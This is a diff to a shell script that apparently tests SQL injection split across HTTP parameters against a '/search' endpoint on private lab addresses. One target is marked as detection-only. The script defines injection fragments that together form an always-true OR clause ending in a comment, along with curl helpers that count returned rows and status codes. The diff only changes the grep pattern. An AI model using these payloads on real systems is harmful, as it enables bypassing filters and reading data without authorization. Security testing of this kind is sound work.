@@ -22,7 +22,7 @@ DETECT="${2:-http://172.30.0.10:8080}"    # :8080 detection-only
 FRAG1="zzz%' OR '1'='"
 FRAG2="1'-- -"
 
-rows(){ curl -s -G "$1/search" "${@:2}" | grep -c '/records/'; }
+rows(){ curl -s -G "$1/search" "${@:2}" | grep -c '/questions/'; }
 code(){ curl -s -G "$1/search" "${@:2}" -o /dev/null -w '%{http_code}'; }
 
 echo "[hpf] fragments: ${FRAG1}  ||  ${FRAG2}"
